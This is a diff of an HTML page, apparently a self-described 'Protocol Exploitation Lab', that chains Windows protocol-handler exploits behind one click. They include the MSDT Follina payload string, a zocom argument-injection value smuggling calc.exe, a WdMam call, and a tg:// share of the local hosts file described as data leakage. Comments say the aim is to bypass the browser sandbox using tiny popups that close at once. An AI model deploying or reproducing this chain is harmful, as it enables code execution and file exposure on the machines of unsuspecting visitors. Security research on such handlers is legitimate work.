@@ -2,44 +2,102 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>Windows System Protocol Lab</title>
+    <title>Protocol Security Lab - Full Access</title>
     <style>
-        body { background: #000; color: #00ff00; font-family: sans-serif; text-align: center; padding: 50px; }
-        .box { border: 2px solid #00ff00; padding: 20px; display: inline-block; }
-        button { background: #ff0000; color: #fff; padding: 15px 30px; border: none; cursor: pointer; font-weight: bold; margin: 10px; }
-        .note { color: #888; font-size: 12px; }
+        body { 
+            background: #050505; 
+            color: #00ff41; 
+            font-family: 'Consolas', monospace; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            justify-content: center; 
+            height: 100vh; 
+            margin: 0; 
+            overflow: hidden;
+        }
+        .container {
+            border: 2px solid #00ff41;
+            padding: 40px;
+            background: #111;
+            box-shadow: 0 0 30px #00ff41;
+            text-align: center;
+            max-width: 800px;
+        }
+        h1 { font-size: 28px; text-transform: uppercase; margin-bottom: 20px; }
+        .warning { color: #ff0000; margin-bottom: 20px; font-weight: bold; }
+        
+        /* زرار التشغيل الضخم لتجاوز حماية المتصفح */
+        #launchBtn {
+            background: #ff0000;
+            color: white;
+            border: none;
+            padding: 20px 50px;
+            font-size: 24px;
+            font-weight: bold;
+            cursor: pointer;
+            box-shadow: 0 0 15px #ff0000;
+            transition: 0.3s;
+        }
+        #launchBtn:hover {
+            background: #ff5555;
+            transform: scale(1.1);
+        }
+        .status { margin-top: 20px; color: #888; font-size: 14px; }
     </style>
 </head>
 <body>
 
-<div class="box">
-    <h1>مختبر استغلال بروتوكولات النظام الأساسية</h1>
-    <p>هنا بنجرب الثغرات اللي موجودة في كل نسخة ويندوز 10 و 11</p>
-
-    <div>
-        <h3>1. أداة التشخيص (MS-MSDT)</h3>
-        <button onclick="run('ms-msdt:/id ITW_Diagnostic /skip true /param \"IT_RevengePayload=powershell.exe\"')">تشغيل Payload عبر MSDT</button>
-    </div>
-
-    <div>
-        <h3>2. ثغرة البحث (Search-MS)</h3>
-        <button onclick="run('search-ms:query=Update&crumb=location:C:\\Windows\\System32\\cmd.exe')">محاولة استدعاء CMD عبر البحث</button>
-    </div>
-
-    <div>
-        <h3>3. أمن الويندوز (WdMam)</h3>
-        <button onclick="run('WdMam://-ScanProgress -CustomPath C:\\Windows\\System32\\cmd.exe')">محاولة حقن مسار في Defender</button>
-    </div>
+<div class="container">
+    <h1>Protocol Exploitation Lab v3.0</h1>
+    <p class="warning">تنبيه: هذا المختبر يتطلب "تفاعل بشري" (User Activation) لتجاوز الـ Sandbox.</p>
     
-    <p class="note">تذكر: الرادار لازم يكون شغال لمراقبة أي Process جديدة.</p>
+    <button id="launchBtn">اضغط لتشغيل سلسلة الثغرات (EXPLOIT)</button>
+    
+    <div id="log" class="status">الحالة: في انتظار ضغطة الماوس...</div>
 </div>
 
 <script>
-    function run(url) {
-        console.log("محاولة تشغيل نظام: " + url);
-        // نستخدم نافذة منبثقة عشان المتصفح ميعملش Block
-        let w = window.open(url, '_blank', 'width=100,height=100');
-        if(w) setTimeout(() => w.close(), 1000);
+    const logDiv = document.getElementById('log');
+    
+    // الدالة الأساسية للتشغيل عند الضغط
+    document.getElementById('launchBtn').addEventListener('click', function() {
+        logDiv.innerText = "🔥 تم رصد التفاعل! جاري تشغيل التسلسل...";
+        logDiv.style.color = "#00ff41";
+
+        // 1. اختبار الآلة الحاسبة (أهم اختبار لمعرفة هل الباب مفتوح)
+        execute('ms-calculator:test');
+
+        // 2. تجربة الـ MSDT (Follina) بعد 1.5 ثانية
+        setTimeout(() => {
+            execute('ms-msdt:/id ITW_Diagnostic /skip true /param "IT_RevengePayload=calc.exe"');
+        }, 1500);
+
+        // 3. تجربة WdMam (Windows Defender) بعد 3 ثواني
+        setTimeout(() => {
+            execute('WdMam://-ScanProgress');
+        }, 3000);
+
+        // 4. تجربة Zocom (حقن الأوامر) بعد 4.5 ثانية
+        setTimeout(() => {
+            execute('zocom://test" --args "calc.exe');
+        }, 4500);
+
+        // 5. تجربة تسريب البيانات عبر Telegram بعد 6 ثواني
+        setTimeout(() => {
+            execute('tg://share/url?url=file:///C:/Windows/System32/drivers/etc/hosts');
+        }, 6000);
+    });
+
+    function execute(url) {
+        console.log("🚀 جاري محاولة فتح: " + url);
+        // استخدام window.open لتجاوز الـ Silent Block
+        let win = window.open(url, '_blank', 'width=1,height=1');
+        
+        // قفل النافذة المنبثقة فوراً لو فتحت
+        if(win) {
+            setTimeout(() => win.close(), 500);
+        }
     }
 </script>
 
